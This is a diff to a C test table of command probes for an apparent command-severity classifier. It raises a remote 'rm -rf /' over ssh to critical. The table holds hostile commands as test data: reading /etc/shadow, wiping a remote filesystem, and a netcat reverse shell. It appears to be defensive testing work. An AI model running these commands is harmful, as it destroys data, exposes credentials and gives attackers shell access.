@@ -129,8 +129,8 @@ static const Probe probes[] = {
     { "sh -c 'cat /etc/shadow'", CMD_PLATFORM_CISCO_IOS, CMD_SENSITIVE, 1 },
 
     /* Appendix: remote and network commands */
-    { "ssh host rm -rf /", CMD_PLATFORM_LINUX, CMD_SENSITIVE, 0 },
-    { "ssh host rm -rf /", CMD_PLATFORM_UNKNOWN, CMD_SENSITIVE, 0 },
+    { "ssh host rm -rf /", CMD_PLATFORM_LINUX, CMD_CRITICAL, 0 },
+    { "ssh host rm -rf /", CMD_PLATFORM_UNKNOWN, CMD_CRITICAL, 0 },
     { "ssh host rm -rf /", CMD_PLATFORM_CISCO_IOS, CMD_SENSITIVE, 0 },
     { "nc -e /bin/sh h 1", CMD_PLATFORM_LINUX, CMD_SENSITIVE, 0 },
     { "nc -e /bin/sh h 1", CMD_PLATFORM_UNKNOWN, CMD_SENSITIVE, 0 },
